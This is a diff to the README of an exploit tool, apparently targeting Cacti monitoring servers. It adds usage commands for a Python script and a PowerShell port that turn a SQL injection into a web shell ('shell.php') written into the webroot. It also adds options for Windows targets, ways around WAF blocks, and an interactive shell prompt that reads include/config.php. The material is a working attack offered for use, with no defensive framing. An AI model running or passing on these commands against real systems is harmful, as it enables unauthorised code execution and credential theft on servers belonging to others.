@@ -34,21 +34,43 @@ Every clause below was hit while validating this, so the tool handles them:
 | webroot unknown / WAF blocks `.php` in odd dirs | candidate walk, stops at the first path that serves the file |
 | `graph_view.php?action=preview` must be requested again | always fired explicitly before hitting realtime |
 
+## Install
+
+```bash
+pip install -r requirements.txt
+```
+
 ## Usage
 
 ```bash
+python 4http2shell.py -u https://target/cacti
+python -X utf8 4http2shell.py -u https://target/cacti -W /var/www/html/cacti -P /usr/bin/php8.2
+python 4http2shell.py -u http://10.0.0.5/cacti --os win -W C:/xampp/htdocs/cacti -i
+python 4http2shell.py -u https://target/cacti -A          # injection proof only
+```
+
+![run](docs/run.txt)
+
+`-i` drops you into a prompt against the shell:
+
+```
+shell ❯ cat include/config.php
+shell ❯ ls -la /var/lib/cacti/rra | head
+shell ❯ exit
+```
+
+Options: `-c` (command used for the verification call, default `id` / `whoami`),
+`-g` / `-l` (skip graph auto detection), `-n` (shell file name), `-s` (injection
+proof window), `-R` (realtime cache dir), `-k` (keep the setting), `--json`. `-h`
+for the rest.
+
+The PowerShell port (`4http2shell.ps1`) takes the same parameters and needs no
+dependencies:
+
+```powershell
 pwsh ./4http2shell.ps1 -Base https://target/cacti
-pwsh ./4http2shell.ps1 -Base https://target/cacti -Webroot /var/www/html/cacti -PhpBin /usr/bin/php8.2
-pwsh ./4http2shell.ps1 -Base http://10.0.0.5/cacti -StageA          # SQLi only, no write
+pwsh ./4http2shell.ps1 -Base http://127.0.0.1:8099 -Os win -Webroot C:/cacti -Interactive
 ```
-
-Windows target:
-
-```bash
-pwsh ./4http2shell.ps1 -Base http://10.0.0.5/cacti -Os win -Webroot C:/xampp/htdocs/cacti
-```
-
-Options: `-Cmd` (command run by the shell, default `id` / `whoami`), `-Sleep` (injection proof window), `-GraphId` / `-LocalDataId` (skip auto detection), `-ShellName`, `-KeepSetting`.
 
 The shell is `shell.php`, base64 packed and written into the webroot. Afterwards:
 
